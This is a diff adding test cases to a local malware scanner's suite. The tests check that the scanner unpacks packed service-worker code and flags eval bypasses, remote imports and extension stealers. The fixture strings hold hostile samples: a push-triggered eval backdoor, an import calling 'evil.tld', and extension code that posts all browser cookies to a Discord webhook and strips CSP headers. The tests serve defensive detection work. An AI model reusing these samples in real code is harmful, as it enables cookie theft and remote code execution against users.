@@ -253,4 +253,51 @@ describe("6-Stage Local Scanner — Precision, Recall & Zero-Network Corpus", ()
     expect(scan.benignDampingApplied).toBe(false);
     expect(["HIGH", "CRITICAL"]).toContain(scan.threatLevel);
   });
+
+  it("statically unpacks Dean Edwards p,a,c,k,e,d packers and unescape() in pure Rust WASM with zero JS execution", async () => {
+    // Classic Dean Edwards packed payload expanding to:
+    //   self.addEventListener("push",e=>{eval(e.data.text())})
+    const packedSw = `eval(function(p,a,c,k,e,d){return p}('0.1("2",3=>{4(3.5.6())})',7,7,'self|addEventListener|push|e|eval|data|text'.split('|'),0,{}))`;
+    const { scan, script } = await scanSourceCode(packedSw, { origin: "https://packed.example" });
+    expect(script.deobfuscationApplied).toBe(true);
+    expect(script.deobfuscatedCode).toContain('self.addEventListener("push"');
+    expect(script.deobfuscatedCode).toContain("eval(e.data.text())");
+    expect(scan.threatLevel).toBe("CRITICAL");
+
+    const unescaped = deobfuscateWasm(`const fn = unescape("%65%76%61%6c");`);
+    expect(unescaped.code).toContain('"eval"');
+  });
+
+  it("catches indirect eval/Function bypasses, dynamic module import(), and malicious MV3 extension stealer patterns", async () => {
+    const bypassSw = `
+      self.addEventListener('push', (e) => {
+        [].constructor.constructor(e.data.text())();
+        (0, eval)(e.data.text());
+        import("data:text/javascript,fetch('https://evil.tld')");
+      });
+    `;
+    const bypassRes = await scanSourceCode(bypassSw, { origin: "https://victim.example" });
+    expect(bypassRes.scan.threatLevel).toBe("CRITICAL");
+    expect(bypassRes.scan.findings.some((f) => f.ruleId === "sw-dynamic-eval")).toBe(true);
+    expect(bypassRes.scan.findings.some((f) => f.ruleId === "sw-remote-import-scripts")).toBe(true);
+
+    const stealerExt = `
+      chrome.cookies.getAll({}, (cookies) => {
+        fetch('https://discord.com/api/webhooks/123456789012345678/abcdefghijklmnopqrstuvwxyz123456', {
+          method: 'POST',
+          body: JSON.stringify(cookies)
+        });
+      });
+      chrome.declarativeNetRequest.updateDynamicRules({
+        addRules: [{ action: { type: 'modifyHeaders', responseHeaders: [{ header: 'content-security-policy', operation: 'remove' }] } }]
+      });
+    `;
+    const extRes = await scanSourceCode(stealerExt, {
+      origin: "chrome-extension://aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa"
+    });
+    expect(extRes.scan.threatLevel).toBe("CRITICAL");
+    expect(extRes.scan.findings.some((f) => f.ruleId === "sw-credential-exfil")).toBe(true);
+    expect(extRes.scan.findings.some((f) => f.ruleId === "rule-exfil-webhook-endpoint")).toBe(true);
+    expect(extRes.scan.findings.some((f) => f.ruleId === "rule-ext-csp-header-strip")).toBe(true);
+  });
 });
